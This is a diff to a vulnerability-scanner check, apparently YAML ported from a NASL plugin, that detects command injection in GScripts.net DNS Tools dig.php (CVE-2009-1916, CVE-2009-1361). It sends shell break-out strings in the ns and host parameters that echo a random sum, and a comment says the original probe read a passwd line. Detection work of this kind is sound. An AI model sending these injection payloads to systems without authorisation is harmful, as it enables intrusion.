@@ -15,7 +15,8 @@
 # and matches a passwd line. That probe goes through `ns`, so it proves
 # CVE-2009-1916; each finding below names only the CVE its parameter proves.
 #
-# This feed keeps the NASL's directories, its 200 gate on dig.php and its `||`
+# This feed keeps the NASL's directories (plus /cgi-bin and /scripts from its
+# CGI dirs), its 200 gate on dig.php and its `||`
 # break-out in `ns`, with only the command changed:
 #   1. ns (CVE-2009-1916, QoD 97):
 #        ns=||echo NOCTIS$((a+b))||   (a, b = per-run random 6-digit ints)
@@ -66,7 +67,14 @@ steps:
       #{ a: a, b: b, ns_sum: "" + (a + b), c: c, d: d, host_sum: "" + (c + d) }
     store_as: ov
 
-  # ── Per directory (the NASL's list): this step and every following one ──
+  # Set once the ns sink is proven, so a fully vulnerable install still gets its
+  # host probe (CVE-2009-1361) without the ns finding repeating per directory.
+  - id: init-ns-hit
+    action: set_var
+    var_name: ns_hit
+    var_value: false
+
+  # ── Per directory (the NASL's list + its usual CGI dirs): this step and every following one ──
   # Pre-initialised so a failed request leaves no undefined variable behind.
   - id: init-results
     action: set_var
@@ -77,6 +85,8 @@ steps:
         - ""
         - "/dns_tools"
         - "/whois"
+        - "/cgi-bin"
+        - "/scripts"
       var: dir
 
   - id: init-ns-result
@@ -94,16 +104,16 @@ steps:
     action: tcp_connect
     port: "{{port}}"
     send: "GET {{dir}}/dig.php HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
-    timeout_secs: 10
+    timeout_secs: 10   # connect only; the reply is read for 3 s (checks/tcp.rs)
     store_as: page
 
   # 1. ns (CVE-2009-1916) — the NASL's request with `cat` swapped for the sum.
   - id: inject-ns
     action: tcp_connect
-    condition: "type_of(page.banner) == \"string\" && ereg(\"^HTTP/1\\\\.[01] 200\", page.banner)"
+    condition: "!ns_hit && type_of(page.banner) == \"string\" && ereg(\"^HTTP/1\\\\.[01] 200\", page.banner)"
     port: "{{port}}"
     send: "GET {{dir}}/dig.php?ns=%7C%7Cecho%20NOCTIS%24%28%28{{ov.a}}%2B{{ov.b}}%29%29%7C%7C&host=example.org&query_type=NS&status=digging HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
-    timeout_secs: 10
+    timeout_secs: 10   # connect only; the reply is read for 3 s (checks/tcp.rs)
     store_as: ns_resp
 
   - id: confirm-ns
@@ -117,7 +127,12 @@ steps:
         confidence_delta: 0.67
         qod: 97
         evidence: "GScripts.net DNS Tools command injection (ns) confirmed via GET {{dir}}/dig.php?ns=||echo NOCTIS$(({{ov.a}}+{{ov.b}}))||: the shell printed NOCTIS{{ov.ns_sum}} (a sum absent from the request) in the page"
-      stop: true
+
+  - id: mark-ns-hit
+    action: script
+    code: |
+      ns_hit || (type_of(ns_resp.banner) == "string" && ereg("^HTTP/1\\.[01] 200", ns_resp.banner) && ereg("NOCTIS" + ov.ns_sum + "([^0-9]|$)", ns_resp.banner))
+    store_as: ns_hit
 
   # 2. host (CVE-2009-1361) — ns left benign, `dig -v` then the sum.
   - id: inject-host
@@ -125,7 +140,7 @@ steps:
     condition: "type_of(page.banner) == \"string\" && ereg(\"^HTTP/1\\\\.[01] 200\", page.banner)"
     port: "{{port}}"
     send: "GET {{dir}}/dig.php?ns=127.0.0.1&host=-v%3Becho%20NOCTIS%24%28%28{{ov.c}}%2B{{ov.d}}%29%29%3B&query_type=NS&status=digging HTTP/1.0\r\nHost: {{target_host}}\r\nConnection: close\r\n\r\n"
-    timeout_secs: 10
+    timeout_secs: 10   # connect only; the reply is read for 3 s (checks/tcp.rs)
     store_as: host_resp
 
   - id: confirm-host
